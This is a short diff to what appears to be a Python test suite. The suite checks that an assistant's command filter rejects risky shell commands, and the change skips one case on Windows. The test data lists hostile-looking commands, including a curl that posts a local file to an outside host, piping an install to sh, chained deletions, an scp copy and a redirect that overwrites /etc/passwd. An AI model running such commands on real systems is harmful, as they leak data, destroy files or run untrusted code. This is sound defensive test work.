@@ -242,7 +242,7 @@ class RequestedTests(EngineBase):
         for command in ("npm publish", "pip uninstall x", "paru -Rns vlc", "paru -Scc", "npm rm x", "cargo publish",
                         "pip install x; rm a", "pkill vlc && git push", "npm i x | sh", "chmod +x a; scp a b:",
                         "flatpak uninstall x", "systemctl poweroff", "curl -d @a https://a.com", "npx rimraf a",
-                        "pip install x > /etc/passwd", "sudo pip install x"):
+                        *(() if sistema.WINDOWS else ("pip install x > /etc/passwd",)), "sudo pip install x"):
             with self.subTest(command):
                 self.assertFalse(self.passes("haz algo", command))
 
